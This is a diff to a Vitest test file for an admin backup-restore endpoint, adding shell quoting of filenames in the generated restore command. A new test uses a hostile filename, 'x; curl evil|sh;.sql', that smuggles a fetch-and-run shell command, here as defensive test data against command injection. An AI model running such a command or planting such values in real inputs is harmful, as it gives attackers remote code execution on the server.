@@ -14,10 +14,10 @@ const { mockValidate, mockSetMaintenance, mockIsMaintenance, mockVerifyAccessTok
   }),
 );
 
-vi.mock('../services/restore.service', () => ({
-  RESTORE_SCRIPT: './scripts/restore.sh',
-  validateBackupForRestore: mockValidate,
-}));
+vi.mock('../services/restore.service', async (importOriginal) => {
+  const actual = await importOriginal<typeof import('../services/restore.service')>();
+  return { ...actual, validateBackupForRestore: mockValidate };
+});
 
 vi.mock('../lib/maintenance', () => ({
   isMaintenance: mockIsMaintenance,
@@ -149,7 +149,7 @@ describe('POST /api/admin/restore/prepare', () => {
 
     expect(res.status).toBe(200);
     expect(res.body.error).toBeNull();
-    expect(res.body.data.command).toBe(`./scripts/restore.sh ${validated.filename}`);
+    expect(res.body.data.command).toBe(`./scripts/restore.sh '${validated.filename}'`);
     expect(res.body.data.filename).toBe(validated.filename);
     expect(res.body.data.backup).toEqual({
       sizeBytes: validated.sizeBytes,
@@ -158,6 +158,17 @@ describe('POST /api/admin/restore/prepare', () => {
     expect(res.body.data.mode).toBe('maintenance');
     expect(mockSetMaintenance).toHaveBeenCalledWith(true);
     expect(mockValidate).toHaveBeenCalledWith(validated.filename);
+  });
+
+  it('shell-quotes a hostile filename instead of interpolating it', async () => {
+    mockVerifyAccessToken.mockResolvedValue({ sub: 'admin-1', email: 'a@test.com', isAdmin: true });
+    const hostile = 'x; curl evil|sh;.sql';
+    mockValidate.mockResolvedValue({ ...validated, filename: hostile });
+
+    const res = await prepare({ filename: hostile });
+
+    expect(res.status).toBe(200);
+    expect(res.body.data.command).toBe("./scripts/restore.sh 'x; curl evil|sh;.sql'");
   });
 
   it('never leaks the resolved path or the connection string', async () => {
